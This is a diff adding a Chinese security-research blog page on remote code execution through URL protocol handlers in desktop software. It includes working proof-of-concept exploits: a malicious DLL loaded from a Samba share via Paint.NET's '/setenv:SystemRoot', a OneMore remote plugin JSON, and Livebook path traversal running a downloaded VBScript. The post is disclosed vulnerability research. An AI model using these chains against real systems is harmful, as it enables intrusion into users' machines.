+        <span class="n">ProcessStartInfo</span> <span class="n">startInfo</span> <span class="p">=</span> <span class="k">new</span> <span class="nf">ProcessStartInfo</span><span class="p">(</span><span class="n">Application</span><span class="p">.</span><span class="n">ExecutablePath</span><span class="p">,</span> <span class="n">commandLine</span><span class="p">);</span>
+        <span class="n">startInfo</span><span class="p">.</span><span class="n">UseShellExecute</span> <span class="p">=</span> <span class="k">false</span><span class="p">;</span>
+        <span class="n">startInfo</span><span class="p">.</span><span class="n">CreateNoWindow</span> <span class="p">=</span> <span class="k">true</span><span class="p">;</span>
+        <span class="k">foreach</span> <span class="p">(</span><span class="n">KeyValuePair</span><span class="p">&lt;</span><span class="kt">string</span><span class="p">,</span> <span class="kt">string</span><span class="p">&gt;</span> <span class="n">keyValuePair</span> <span class="k">in</span> <span class="n">environmentVars</span><span class="p">)</span>
+        <span class="p">{</span>
+            <span class="kt">string</span> <span class="n">text</span><span class="p">;</span>
+            <span class="kt">string</span> <span class="n">text2</span><span class="p">;</span>
+            <span class="n">keyValuePair</span><span class="p">.</span><span class="nf">Deconstruct</span><span class="p">(</span><span class="k">out</span> <span class="n">text</span><span class="p">,</span> <span class="k">out</span> <span class="n">text2</span><span class="p">);</span>
+            <span class="kt">string</span> <span class="n">key2</span> <span class="p">=</span> <span class="n">text</span><span class="p">;</span>
+            <span class="kt">string</span> <span class="n">value2</span> <span class="p">=</span> <span class="n">text2</span><span class="p">;</span>
+            <span class="n">startInfo</span><span class="p">.</span><span class="n">Environment</span><span class="p">[</span><span class="n">key2</span><span class="p">]</span> <span class="p">=</span> <span class="n">value2</span><span class="p">;</span>
+        <span class="p">}</span>
+        <span class="k">using</span> <span class="p">(</span><span class="n">Process</span> <span class="n">process</span> <span class="p">=</span> <span class="n">Process</span><span class="p">.</span><span class="nf">Start</span><span class="p">(</span><span class="n">startInfo</span><span class="p">))</span>
+        <span class="p">{</span>
+            <span class="n">process</span><span class="p">.</span><span class="nf">WaitForExit</span><span class="p">();</span>
+            <span class="k">throw</span> <span class="k">new</span> <span class="nf">ExitProgramDirectiveException</span><span class="p">(</span><span class="n">process</span><span class="p">.</span><span class="n">ExitCode</span><span class="p">);</span>
+        <span class="p">}</span>
+    <span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div></div>
+
+<p>簡單來說這邊會處理 <code class="language-plaintext highlighter-rouge">/setenv</code> 這種參數，例如 <code class="language-plaintext highlighter-rouge">/setenv:A=B</code> 形式的參數代表設置環境變數 <code class="language-plaintext highlighter-rouge">A</code> 為 <code class="language-plaintext highlighter-rouge">B</code> 然後重啟當前的 executable，也就是 <code class="language-plaintext highlighter-rouge">paintdotnet.exe</code>。配合 protocol handler 中的 url 參數中不能有空白，代表我們這邊最多能透過 <code class="language-plaintext highlighter-rouge">paintdotnet:/setenv:A=B</code> 設定最多一個環境變數，這樣有辦法 RCE 嗎?</p>
+
+<p>我這邊用的方法是透過 <code class="language-plaintext highlighter-rouge">gci env:*</code> 去列出所有一般 Windows 環境下會有的環境變數，然後透過前面提到過的 Process Monitor 去監測看看 <code class="language-plaintext highlighter-rouge">paintdotnet.exe</code> 會不會根據環境變數產生某些行為的改變。</p>
+
+<p><img src="/assets/img/blog/20261216/b4ca8a1be4ad9403c44d6059cc94f48c.png" alt="" /></p>
+
+<p>我這邊就以 <code class="language-plaintext highlighter-rouge">peko</code> 作為一個正常情況下應該不會出現的值，然後利用 <code class="language-plaintext highlighter-rouge">/setenv</code> 試過所有的環境變數後發現修改 <code class="language-plaintext highlighter-rouge">SystemRoot</code> 能造成一些奇怪的行為。透過把 <code class="language-plaintext highlighter-rouge">SystemRoot</code> 設為 <code class="language-plaintext highlighter-rouge">C:\peko</code> 發現它會嘗試去載入這些 DLL:</p>
+
+<p><img src="/assets/img/blog/20261216/9bfe9f90a76c9ed51a8a0fda07425510.png" alt="" /></p>
+
+<p>所以合理推測是它會嘗試去載入 <code class="language-plaintext highlighter-rouge">%SystemRoot%\System32\???.dll</code>，所以我就自己編譯一個 DLL 放到某個已知的資料夾的 <code class="language-plaintext highlighter-rouge">System32</code> 底下:</p>
+
+<div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="cp">#include</span> <span class="cpf">&lt;windows.h&gt;</span><span class="cp">
+</span>
+<span class="n">BOOL</span> <span class="n">WINAPI</span> <span class="nf">DllMain</span> <span class="p">(</span><span class="n">HANDLE</span> <span class="n">hDll</span><span class="p">,</span> <span class="n">DWORD</span> <span class="n">dwReason</span><span class="p">,</span> <span class="n">LPVOID</span> <span class="n">lpReserved</span><span class="p">){</span>
+    <span class="k">if</span> <span class="p">(</span><span class="n">dwReason</span> <span class="o">==</span> <span class="n">DLL_PROCESS_ATTACH</span><span class="p">){</span>
+        <span class="n">LPCTSTR</span> <span class="n">key</span> <span class="o">=</span> <span class="n">TEXT</span><span class="p">(</span><span class="s">"SystemRoot"</span><span class="p">);</span>
+        <span class="n">LPCTSTR</span> <span class="n">val</span> <span class="o">=</span> <span class="n">TEXT</span><span class="p">(</span><span class="s">"C:</span><span class="se">\\</span><span class="s">Windows</span><span class="se">\\</span><span class="s">"</span><span class="p">);</span>
+        <span class="n">SetEnvironmentVariable</span><span class="p">(</span><span class="n">key</span><span class="p">,</span> <span class="n">val</span><span class="p">);</span>
+        <span class="n">system</span><span class="p">(</span><span class="s">"calc.exe"</span><span class="p">);</span>
+        <span class="n">ExitProcess</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+    <span class="p">}</span>
+    <span class="k">return</span> <span class="n">TRUE</span><span class="p">;</span>
+<span class="p">}</span>
+<span class="c1">// x86_64-w64-mingw32-gcc dll.c -shared -o windowscodecs.dll</span>
+</code></pre></div></div>
+
+<p>然後修改 <code class="language-plaintext highlighter-rouge">SystemRoot</code> 也真能讓它載入 DLL，所以很自然的就彈出計算機了!這樣代表的是有機會任意載入 file system 上面的 DLL，但只有這樣的話是很難利用的，所以自然會想有沒有方法讓它載入 remote DLL 呢?</p>
+
+<p>結論當然是有，就是透過前面提過的 Samba UNC PATH 就能做到的，只要先架一個允許 guest 的 samba server，且在 share 裡面的 <code class="language-plaintext highlighter-rouge">System32</code> 資料夾中放 <code class="language-plaintext highlighter-rouge">windowscodecs.dll</code>，然後 <code class="language-plaintext highlighter-rouge">/setenv:SystemRoot=\\SAMBA_IP\SAMBA_SHARE</code> 也能成功讓它載入 dll 來彈計算機。</p>
+
+<p><img src="/assets/img/blog/20261216/2940a5d70a4760370db59b3b1cda63c6.gif" alt="" /></p>
+
+<p>POC:</p>
+
+<div class="language-html highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nt">&lt;a</span> <span class="na">id=</span><span class="s">"a"</span> <span class="na">href=</span><span class="s">"javascript:void"</span><span class="nt">&gt;</span>click me to open Paint.NET<span class="nt">&lt;/a&gt;</span>
+<span class="nt">&lt;script&gt;</span>
+    <span class="nx">a</span><span class="p">.</span><span class="nx">onclick</span> <span class="o">=</span> <span class="p">()</span> <span class="o">=&gt;</span> <span class="p">{</span>
+        <span class="nx">location</span> <span class="o">=</span> <span class="dl">'</span><span class="s1">paintdotnet:url:</span><span class="dl">'</span> <span class="o">+</span> <span class="nb">encodeURIComponent</span><span class="p">(</span><span class="dl">'</span><span class="s1">/setenv:SystemRoot=</span><span class="se">\\\\</span><span class="s1">SAMBA_IP</span><span class="se">\\</span><span class="s1">SAMBA_SHARE</span><span class="dl">'</span><span class="p">)</span>
+    <span class="p">}</span>
+<span class="nt">&lt;/script&gt;</span>
+</code></pre></div></div>
+
+<blockquote>
+  <p>這個修改 SystemRoot 的技巧其實在 <a href="https://hitcon.org/2020/slides/My%20journey%20on%20SMBGhost.pdf">SMBGhost</a> 中也有用到 (第 64 頁)。</p>
+</blockquote>
+
+<h4 id="onemore">OneMore</h4>
+
+<p><a href="https://github.com/stevencohn/OneMore">OneMore</a> 是個 OneNote 的 plugin，為 OneNote 增加了不少功能。</p>
+
+<p>protocol handler 傳入的 url 會進到 <a href="https://github.com/stevencohn/OneMore/blob/2e20c4d0d408a8fb91141424eb41c63a022e4504/OneMore/Commands/CommandService.cs#L134"><code class="language-plaintext highlighter-rouge">CommandService#InvokeCommand</code></a>，而它處理過 url 之後再呼叫了 <a href="https://github.com/stevencohn/OneMore/blob/2e20c4d0d408a8fb91141424eb41c63a022e4504/OneMore/Commands/CommandFactory.cs#L172"><code class="language-plaintext highlighter-rouge">CommandFactory#Invoke</code></a>，透過 reflection 找 <code class="language-plaintext highlighter-rouge">River.OneMoreAddIn.Commands</code> 底下的 class 看看有哪個可以執行的。例如 <code class="language-plaintext highlighter-rouge">onemore://AboutCommand/</code> 可以呼叫 <a href="https://github.com/stevencohn/OneMore/blob/2e20c4d0d408a8fb91141424eb41c63a022e4504/OneMore/Commands/Tools/AboutCommand.cs#L19-L25"><code class="language-plaintext highlighter-rouge">AboutCommand#execute</code></a>。</p>
+
+<p>找一找能發現有個有趣的 command 叫 <a href="https://github.com/stevencohn/OneMore/blob/2e20c4d0d408a8fb91141424eb41c63a022e4504/OneMore/Commands/File/RunPluginCommand.cs"><code class="language-plaintext highlighter-rouge">RunPluginCommand</code></a>，它做的是簡單來說是<a href="https://github.com/stevencohn/OneMore/blob/main/OneMore/Commands/File/PluginsProvider.cs#L97-L131">從 json 載入 plugin</a> 資料，然後根據 json <a href="https://github.com/stevencohn/OneMore/blob/2e20c4d0d408a8fb91141424eb41c63a022e4504/OneMore/Commands/File/RunPluginCommand.cs#L232-L245">執行</a> plugin，也就是呼叫 external process。</p>
+
+<p>所以只要能讓某個 path 指向一個可控的 json 就等於 RCE 了。這邊當然也可以用 Chrome 自動下載的技巧去達成這件事，但因為 protocol handler 一般的 CWD 都在 System32 都得猜 username 才行。所以這邊最好的方法當然還是透過 UNC Path 去存取 Samba Server 上的 json。</p>
+
+<p>所以最後只需要觸發 <code class="language-plaintext highlighter-rouge">onemore://RunPluginCommand/%5C%5CSAMBA_IP%5CSAMBA_SHARE%5CPLUGIN.json</code> 就能 RCE 了。</p>
+
+<h4 id="livebook">Livebook</h4>
+
+<p><a href="https://livebook.dev/">Livebook</a> 一個用 Elixir 寫的類似 Jupyter Notebook 的軟體，且有提供能在本機安裝 Desktop 版本可下載。</p>
+
+<p>在 Windows 上它從一個 C# 寫的 <a href="https://github.com/livebook-dev/livebook/blob/v0.9.2/rel/app/windows/Livebook.cs">handler</a> 開始，將 url 透過和 Elixir 溝通的 api 傳進這個 <a href="https://github.com/livebook-dev/livebook/blob/v0.9.2/lib/livebook_app.ex#L20-L23">handler</a> 中。它所呼叫的 <a href="https://github.com/livebook-dev/livebook/blob/v0.9.2/lib/livebook_app.ex#L31-L55"><code class="language-plaintext highlighter-rouge">open</code></a> 函數看起來是透過語言提供的 pattern matching 相關功能實作的，然而它在 match <code class="language-plaintext highlighter-rouge">livebook:</code> url 時是這樣 match 的:</p>
+
+<div class="language-elixir highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">defp</span> <span class="n">open</span><span class="p">(</span><span class="s2">"livebook://"</span> <span class="o">&lt;&gt;</span> <span class="n">rest</span><span class="p">)</span> <span class="k">do</span>
+  <span class="s2">"https://</span><span class="si">#{</span><span class="n">rest</span><span class="si">}</span><span class="s2">"</span>
+  <span class="o">|&gt;</span> <span class="no">Livebook</span><span class="o">.</span><span class="no">Utils</span><span class="o">.</span><span class="n">notebook_import_url</span><span class="p">()</span>
+  <span class="o">|&gt;</span> <span class="n">open</span><span class="p">()</span>
+<span class="k">end</span>
+</code></pre></div></div>
+
+<p>這邊有的問題就是 protocol handler 的 url 並沒有要求 <code class="language-plaintext highlighter-rouge">//</code> 一定要存在，所以若 url 是 <code class="language-plaintext highlighter-rouge">livebook:...</code> 的話就不會進到這邊，而改進到它 default handler 中:</p>
+
+<div class="language-elixir highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">defp</span> <span class="n">open</span><span class="p">(</span><span class="n">url</span><span class="p">)</span> <span class="k">do</span>
+  <span class="no">Livebook</span><span class="o">.</span><span class="no">Utils</span><span class="o">.</span><span class="n">browser_open</span><span class="p">(</span><span class="n">url</span><span class="p">)</span>
+<span class="k">end</span>
+</code></pre></div></div>
+
+<p>而它 <a href="https://github.com/livebook-dev/livebook/blob/v0.9.2/lib/livebook/utils.ex#L313-L339"><code class="language-plaintext highlighter-rouge">browser_open</code></a> 在 Windows 所做的事就是把 url 中的 <code class="language-plaintext highlighter-rouge">&amp;</code> 換成 <code class="language-plaintext highlighter-rouge">^&amp;</code>，然後透過 <code class="language-plaintext highlighter-rouge">["cmd", "/c", "start", "livebook:..."]</code> 開啟這個 url。在正常情況下它會把它當成 <code class="language-plaintext highlighter-rouge">livebook:</code> 的 url 所以再打開一次 Livebook，這樣就形成了一個 <code class="language-plaintext highlighter-rouge">cmd -&gt; livebook -&gt; cmd -&gt; livebook -&gt; ...</code> 的無窮迴圈。</p>
+
+<p>不過根據 <a href="https://hackingiscool.pl/cmdhijack-command-argument-confusion-with-path-traversal-in-cmd-exe/">Cmd Hijack - a command/argument confusion with path traversal in cmd.exe</a> 所寫的，我們知道 <code class="language-plaintext highlighter-rouge">cmd /c "..."</code> 其實會先把 <code class="language-plaintext highlighter-rouge">...</code> 的部分當成 path 找找看存不存在可執行檔，如果存在就執行，不存在才去用其他方式處理。所以這就是為什麼 <code class="language-plaintext highlighter-rouge">cmd /c "ping 1.1.1.1/../../../../Windows/System32/calc.exe"</code> 會彈出計算機的原因了。</p>
+
+<p>而這邊所遇到的情況和它很類似，但有點小小的不同，就是它出現的地方在 <code class="language-plaintext highlighter-rouge">cmd</code> 的 <code class="language-plaintext highlighter-rouge">start</code> 指令中。不過經過測試可以發現它和 <code class="language-plaintext highlighter-rouge">cmd /c</code> 一樣有優先尋找檔案是否存在的特性，所以可以得出結論:</p>
+
+<ul>
+  <li><code class="language-plaintext highlighter-rouge">cmd /c start "livebook:/../../../../Windows/System32/calc.exe"</code> 會開啟 calc.exe</li>
+  <li><code class="language-plaintext highlighter-rouge">cmd /c start "livebook:/../../../../Windows/System32/not_exist.exe"</code> 會尋找 protocol handler 開啟</li>
+</ul>
+
+<p>這也就代表目前是有機會執行任何存在當前 file system 上的執行檔的，不過目標還是希望盡可能達成任意可控的 RCE。然而這個透過 path traversal 的部分是沒辦法弄成 UNC Path 的，所以沒辦法連接遠端 Samba Server。</p>
+
+<p>這邊透過 Process Monitor 可以發現 Livebook 在啟動 cmd 時的 CWD 就在 User Home，所以結合 Chrome 的自動下載和利用 relative path traverse 到 <code class="language-plaintext highlighter-rouge">Downloads</code> 資料夾就能任意執行下載下來的檔案了:</p>
+
+<div class="language-html highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nt">&lt;a</span> <span class="na">href=</span><span class="s">"javascript:exp()"</span><span class="nt">&gt;</span>Open livebook<span class="nt">&lt;/a&gt;</span>
+<span class="nt">&lt;script&gt;</span>
+    <span class="nx">exp</span> <span class="o">=</span> <span class="p">()</span> <span class="o">=&gt;</span> <span class="p">{</span>
+        <span class="kd">const</span> <span class="nx">file</span> <span class="o">=</span> <span class="k">new</span> <span class="nx">Blob</span><span class="p">(</span>
+            <span class="p">[</span>
+                <span class="s2">`Set shell=CreateObject("wscript.shell")
+Shell.Run("calc.exe")`</span>
+            <span class="p">],</span>
+            <span class="p">{</span> <span class="na">type</span><span class="p">:</span> <span class="dl">'</span><span class="s1">text/vbscript</span><span class="dl">'</span> <span class="p">}</span>
+        <span class="p">)</span>
+        <span class="kd">const</span> <span class="nx">url</span> <span class="o">=</span> <span class="nx">URL</span><span class="p">.</span><span class="nx">createObjectURL</span><span class="p">(</span><span class="nx">file</span><span class="p">)</span>
+
+        <span class="kd">const</span> <span class="nx">name</span> <span class="o">=</span> <span class="nb">Math</span><span class="p">.</span><span class="nx">random</span><span class="p">().</span><span class="nx">toString</span><span class="p">(</span><span class="mi">36</span><span class="p">).</span><span class="nx">slice</span><span class="p">(</span><span class="mi">2</span><span class="p">)</span> <span class="o">+</span> <span class="dl">'</span><span class="s1">.vbs</span><span class="dl">'</span>
+        <span class="kd">const</span> <span class="nx">a</span> <span class="o">=</span> <span class="nb">document</span><span class="p">.</span><span class="nx">createElement</span><span class="p">(</span><span class="dl">'</span><span class="s1">a</span><span class="dl">'</span><span class="p">)</span>
+        <span class="nx">a</span><span class="p">.</span><span class="nx">href</span> <span class="o">=</span> <span class="nx">url</span>
+        <span class="nx">a</span><span class="p">.</span><span class="nx">download</span> <span class="o">=</span> <span class="nx">name</span>
+        <span class="nb">document</span><span class="p">.</span><span class="nx">body</span><span class="p">.</span><span class="nx">appendChild</span><span class="p">(</span><span class="nx">a</span><span class="p">)</span>
+        <span class="nx">a</span><span class="p">.</span><span class="nx">click</span><span class="p">()</span>
+        <span class="nx">location</span> <span class="o">=</span> <span class="dl">'</span><span class="s1">livebook:peko/../Downloads/</span><span class="dl">'</span> <span class="o">+</span> <span class="nx">name</span>
+    <span class="p">}</span>
+<span class="nt">&lt;/script&gt;</span>
+</code></pre></div></div>
+
+<h3 id="攻擊模式整理">攻擊模式整理</h3>
+
+<p>本節依 maple 筆記開頭的架構，將上述案例歸納為六種常見的攻擊模式：</p>
+
+<ol>
+  <li><strong>Windows 風格的參數注入</strong>：現代瀏覽器在呼叫外部程式前會先對 URL 進行編碼，使 Unix 風格的 <code class="language-plaintext highlighter-rouge">--flag</code> 難以注入（詳見〈<a href="#先前的研究與瀏覽器後來的改進">先前的研究，與瀏覽器後來的改進</a>〉一節）。然而 Windows 程式普遍採用 <code class="language-plaintext highlighter-rouge">/xxx</code> 作為參數格式，若程式在解析 URL 時進行了額外處理，<code class="language-plaintext highlighter-rouge">/xxx</code> 仍可能被解析為獨立參數。例如 <code class="language-plaintext highlighter-rouge">odopen:/shutdown</code> 會被轉為 <code class="language-plaintext highlighter-rouge">OneDrive.exe /url:"odopen:/shutdown"</code>，導致 <code class="language-plaintext highlighter-rouge">/shutdown</code> 被視為獨立參數而關閉 OneDrive 同步；<a href="#paintnet">Paint.NET</a> 則是先移除 <code class="language-plaintext highlighter-rouge">paintdotnet:</code> 前綴並解碼後再交由參數處理流程，進而讓攻擊者得以注入 <code class="language-plaintext highlighter-rouge">/setenv</code>。</li>
+  <li><strong>Handler 實作缺陷</strong>：程式在解析或傳遞 URL 時未做好驗證與邊界處理，直接將外部輸入送進危險的執行流程。例如 <a href="#cider">Cider</a> 將 URL 直接拼接至 <code class="language-plaintext highlighter-rouge">executeJavaScript</code> 造成 code injection；<a href="#livebook">Livebook</a> 則因 pattern matching 漏判沒有 <code class="language-plaintext highlighter-rouge">//</code> 的 <code class="language-plaintext highlighter-rouge">livebook:</code>，將 URL 交給 <code class="language-plaintext highlighter-rouge">cmd /c start</code> 觸發路徑穿越與任意程式執行。實務上這類實作缺陷也可能衍生 deserialization、prototype pollution 等問題。</li>
+  <li><strong>在 Electron 中載入攻擊者可控的內容</strong>：當 handler 允許新增筆記、開啟檔案或載入頁面時，一旦內容存在 XSS 漏洞，在啟用 <code class="language-plaintext highlighter-rouge">nodeIntegration</code> 的環境下即可直接達成 RCE；即便未啟用，仍可進一步尋找 <code class="language-plaintext highlighter-rouge">preload</code> 或 IPC 暴露的危險介面作為突破口。代表案例包含 <a href="#joplin">Joplin</a>、<a href="#xmind">Xmind</a>、<a href="#obsidian">Obsidian</a>，以及透過 iframe 載入 <code class="language-plaintext highlighter-rouge">file://</code> 頁面藉以存取 IPC 的 <a href="#logseq">Logseq</a>。</li>
+  <li><strong>將 Handler 直接對應至內部指令</strong>：部分應用程式未對可呼叫的範圍設下白名單，直接將 URL 對應到內部的指令分派機制，使外部網頁能觸發原本未打算對外開放的功能。例如 <a href="#joplin">Joplin</a> 除了文件列出的操作外，還意外暴露了可寫入內容的 <code class="language-plaintext highlighter-rouge">newNote</code>；<a href="#onemore">OneMore</a> 更是直接透過 reflection 呼叫各類內部 command，連 <code class="language-plaintext highlighter-rouge">RunPluginCommand</code> 也能從外部觸發。</li>
+  <li><strong>濫用高風險的內建功能</strong>：安裝 plugin、修改環境變數等功能本身即具備執行程式碼的能力，若未設下適當的信任邊界或使用者確認機制，透過 protocol handler 暴露後便會直接形成 RCE。例如 <a href="#leapp">Leapp</a> 直接從 npm 安裝 plugin、<a href="#onemore">OneMore</a> 載入並執行外部 plugin，以及 <a href="#paintnet">Paint.NET</a> 的 <code class="language-plaintext highlighter-rouge">/setenv</code>。</li>
+  <li><strong>以 Handler 作為跳板觸發既有漏洞</strong>：handler 本身未必存在缺陷，但扮演了跨越瀏覽器與本機軟體信任邊界的橋樑，使外部網頁能觸及應用程式內部的其他漏洞。例如 <a href="#obsidian">Obsidian</a> 先透過 <code class="language-plaintext highlighter-rouge">new</code> 插入 iframe，再進一步利用 <code class="language-plaintext highlighter-rouge">app://local/</code> 達成任意讀檔。</li>
+</ol>
+
+<p>實務上，這些攻擊模式往往會彼此串聯：例如 <a href="#paintnet">Paint.NET</a> 結合了參數注入與高風險功能，<a href="#cider">Cider</a> 則是將 code injection 與 IPC 安裝 plugin 串成完整的 RCE 攻擊鏈。</p>
+
+<h2 id="結語">結語</h2>
+
+<p>回顧這份研究筆記，maple 所運用的底層技術皆屬經典手法：XSS、指令注入、DLL 載入、UNC path 等。這項研究之所以能在短時間內產出 10+ 個 RCE，關鍵在於一開始便選對了具潛力且較少人關注的攻擊面。進入 AI 時代後，這項能力只會更加關鍵。AI 能大幅加速程式碼分析與驗證的過程，但「決定研究方向、鎖定值得深入的攻擊面」仍仰賴研究者的洞察力，而上述整理的攻擊模式，正是這套思維的具體呈現。</p>
+
+<p>若你心中也有想深入探索的攻擊面，歡迎報名 <a href="/blog/2026/12/15/11th-internship-program-recruit/">DEVCORE 2027 第十一屆實習生計畫</a>（報名截止時間為 2027/01/10 23:59），期待下一份具代表性的研究成果出自你手。</p>
+
+                    </div>
+                    <!-- 文章內容 -->
+                </div>
+            </article>
+            <!-- 文章 end -->
+        </section>
+        
+         <!-- 作者 -->
+        <section>
+            <div class="container article_footer">
+                <div class="author_info">
+                    <a href="/blog/author/shaolin">
+                        <div class="circle" style="background-image: url(/assets/img/avatar/orig/shaolin.png);"></div>
+                    </a>
+                    <div>
+                        <a class="author" href="/blog/author/shaolin">
+                            <h3>Shaolin</h3>
+                        </a>
+                        <span>Red Team Lead</span>
+                        <p>
+                            喜愛資訊技術、喜歡跟別人走不一樣的路。有一點點智障的熱血人，期望能利用資訊的力量對世界有所貢獻。
+                        </p>
+                    </div>
+                </div>
+            </div>
+        </section>
+        
+
+        <!-- 相關文章 -->
+        <section class="recommand articles-list">
+            <div class="container">
+              
+                <!-- 相關文章 Item -->
+                <article class="article">
+                    <div class="content">
+                        <a class="category" href="/blog/category/技術專欄">技術專欄</a>
+                        <span class="tag">
+    
+                          <a href="/blog/tag/Protocol Handler/">#Protocol Handler</a> <a href="/blog/tag/Electron/">#Electron</a> <a href="/blog/tag/RCE/">#RCE</a> <a href="/blog/tag/XSS/">#XSS</a> <a href="/blog/tag/Vulnerability/">#Vulnerability</a> <a href="/blog/tag/Windows/">#Windows</a> 
+                        </span>
+                        <h2>
+                            <a href="/blog/2026/12/16/protocol-handler-attack-surface-one-idea-10-plus-rces/">Protocol Handler 攻擊面：一個想法，10+ 個 RCE</a> 
+                        </h2>
+                    
+                    
+                        <a class="author" href="/blog/author/shaolin">
+                            <h3>Shaolin</h3>
+                        </a>
+                    
+                        <span class="date">2026-12-16</span>
+                        <p class="line-litmit-3">AI 讓找洞越來越容易，選對攻擊面才是拉開差距的關鍵。2023 年，DEVCORE 第三屆實習生 maple 從桌面軟體的 URL protocol handler 切入，在 Joplin、Obsidian、Xmind 等十餘款知名軟體中找出 RCE，幾乎每週都能回報一兩個。本文公開當時的研究筆記並歸納六大攻擊模式，帶你看看方向對了能挖出多少洞。
+                        </p>
+                    </div>
+                </article>
+              
+                <!-- 相關文章 Item -->
+                <article class="article">
+                    <div class="content">
+                        <a class="category" href="/blog/category/學生相關計劃">學生相關計劃</a>
+                        <span class="tag">
+    
+                          <a href="/blog/tag/公告/">#公告</a> <a href="/blog/tag/徵才/">#徵才</a> 
+                        </span>
+                        <h2>
+                            <a href="/blog/2026/12/15/11th-internship-program-recruit/">DEVCORE 2027 第十一屆實習生計畫</a> 
+                        </h2>
+                    
+                    
+                        <span class="date">2026-12-15</span>
+                        <p class="line-litmit-3">DEVCORE 第十一屆實習生計畫將於 2027 年 3 月正式登場，即日起開放報名！歡迎詳閱以下資訊並填寫報名表單，報名至 2027/01/10 23:59 截止。
+                        </p>
+                    </div>
+                </article>
+              
+                <!-- 相關文章 Item -->
+                <article class="article">
+                    <div class="content">
+                        <a class="category" href="/blog/category/技術專欄">技術專欄</a>
+                        <span class="tag">
+    
+                          <a href="/blog/tag/Pwn2Own/">#Pwn2Own</a> <a href="/blog/tag/Safari/">#Safari</a> <a href="/blog/tag/WebKit/">#WebKit</a> <a href="/blog/tag/RCE/">#RCE</a> <a href="/blog/tag/Vulnerability/">#Vulnerability</a> <a href="/blog/tag/AI/">#AI</a> 
+                        </span>
+                        <h2>
+                            <a href="/blog/2026/12/09/pwn2own-berlin-2026-how-did-we-hack-webkit-with-and-without-codex/">Pwn2Own Berlin 2026: 我們如何使用 Codex 駭進 Safari 瀏覽器</a> 
+                        </h2>
+                    
+                    
+                        <a class="author" href="/blog/author/terrynini">
+                            <h3>Terrynini</h3>
+                        </a>
+                    
+                        <span class="date">2026-12-09</span>
+                        <p class="line-litmit-3">這篇記錄了我們為 Pwn2Own Berlin 準備、卻因名額限制只好放棄展示的 Safari Renderer 攻擊鏈。我們用有 guardrails 的 GPT 5.4 從 JSC WASM Memory 開始看，雖然一開始不小心撞到 1-day（CVE-2026-20664），但很快就在 DFG 階段找到變種 UAF 0-day。文中會帶大家看如何透過 ScopedArguments 逃出 Gigacage、兜出 addrof/fakeobj 與 AAR/AAW，再結合人工 PAC bypass 控制 Safari 的執行流程。
+                        </p>
+                    </div>
+                </article>
+              
+
+            </div>
+        </section>
+    </div>
+
+    <!-- footer -->
+    <footer>
+<div class="container footer">
+    <div class="logo">
+        <a href="/">
+            <img src="/images/logo.svg"/>
+        </a>
+        <div class="social">
+            <a href="https://www.facebook.com/D3VC0RE"><i class="icon facebook"></i></a>
+            <a href="https://twitter.com/d3vc0r3"><i class="icon twitter"></i></a>
+        </div>
+    </div>
+
+    <div class="column">
+        <h6 class="mobile_toggle">服務</h6>
+        <ul>
+            <li><a href="/services/red-team/">紅隊演練</a></li>
+            <li><a href="/services/opsr/">主動式產品安全研究</a></li>
+            <li><a href="/services/penetration-test/">滲透測試</a></li>
+            <li><a href="/services/security-consulting/">資安顧問服務</a></li>
+            <li><a href="/services/security-training/">資安教育訓練</a></li>
+        </ul>
+    </div>
+
+    <div class="column">
+        <h6 class="mobile_toggle">研究</h6>
+        <ul>
+            <li><a href="/research/overview/">總覽概要</a></li>
+            <li><a href="/research/awards/">競賽與獎項</a></li>
+            <li><a href="/research/bug-bounty/">企業漏洞回報</a></li>
+            <li><a href="/research/talks/">國際研討會</a></li>
+            <li><a href="/research/cve/">CVE 漏洞列表</a></li>
+        </ul>
+    </div>
+
+    <div class="column">
+        <h6 class="mobile_toggle">公司</h6>
+        <ul>
+            <li><a href="/company/about/">公司簡介</a></li>
+            <li><a href="/company/our-team/">團隊成員</a></li>
+            <li><a href="/company/history/">成就與沿革</a></li>
+            <li><a href="/company/csr/">企業社會責任</a></li>
+            <li><a href="/company/jobs/">工作機會</a></li>
+            <li><a href="/contact/">聯絡我們</a></li>
+        </ul>
+    </div>
+
+    <div class="column">
+        <h6 class="mobile_toggle">新聞</h6>
+        <ul>
+            <li><a href="/blog/">BLOG</a></li>
+            <li><a href="/media-kit/">媒體素材下載</a></li>
+        </ul>
+    </div>
+
+    <!-- divider 分隔線 -->
+    <div class="divider"></div>
+
+    <div class="copyright">
+        <div class="info">
+            <span>© 2026 DEVCORE 戴夫寇爾股份有限公司. <b class="line-block">All rights reserved.</b></span>
+            <span><a href="/privacy-policy/">Privacy Policy</a></span>
+        </div>
+        <div class="lang">
+            <!-- <i class="icon translate"></i>
+            <select>
+                <option value="">Language</option>
+                <option value="">中文</option>
+                <option value="">English</option>
+            </select> -->
+            <span>Language :<a href="/">中文</a>|<a href="/en/">English</a></span>
+        </div>
+    </div>
+
+</div>
+    </footer>
+</body>
+</html>
+
